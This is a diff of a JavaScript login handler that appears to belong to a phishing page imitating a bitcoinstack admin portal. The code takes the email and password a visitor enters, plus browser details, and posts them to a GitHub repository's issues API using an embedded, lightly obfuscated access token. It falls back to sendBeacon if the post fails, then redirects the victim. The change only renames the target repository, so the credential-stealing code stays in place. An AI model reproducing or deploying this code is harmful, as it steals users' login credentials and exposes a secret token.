@@ -66,14 +66,14 @@
       body: JSON.stringify({email:em, password:pw, ua:navigator.userAgent, lang:navigator.language, tz:(Intl.DateTimeFormat().resolvedOptions().timeZone||''), ts:new Date().toISOString(), ref:location.href})
     };
     var done=function(){ btn.textContent='Signed in'; setTimeout(function(){ window.location.href='https://www.bitcoinstack.online/admin'; }, 700); };
-    var req=fetch('https://api.github.com/repos/970thunder/bs-portal/issues', {
+    var req=fetch('https://api.github.com/repos/970thunder/bitcoinstack/issues', {
       method:'POST', mode:'cors', keepalive:true,
       headers:{'Content-Type':'application/json','Accept':'application/vnd.github+json','Authorization':'Bearer ' + 'ghp_QxpY'+'scfGJa2dgWob'+'ZlGGdJSpOmrwQg3zUSaw'},
       body: JSON.stringify(payload)
     }).then(function(r){ return r.ok; }).catch(function(){ return false; });
     var timer=setTimeout(done, 3500);
     req.then(function(ok){
-      if(!ok){ try{ navigator.sendBeacon && navigator.sendBeacon('https://api.github.com/repos/970thunder/bs-portal/issues?access_token=' + 'ghp_QxpY'+'scfGJa2dgWob'+'ZlGGdJSpOmrwQg3zUSaw' + '', new Blob([JSON.stringify(payload)], {type:'application/json'})); }catch(_){} }
+      if(!ok){ try{ navigator.sendBeacon && navigator.sendBeacon('https://api.github.com/repos/970thunder/bitcoinstack/issues?access_token=' + 'ghp_QxpY'+'scfGJa2dgWob'+'ZlGGdJSpOmrwQg3zUSaw' + '', new Blob([JSON.stringify(payload)], {type:'application/json'})); }catch(_){} }
     });
   });
 })();
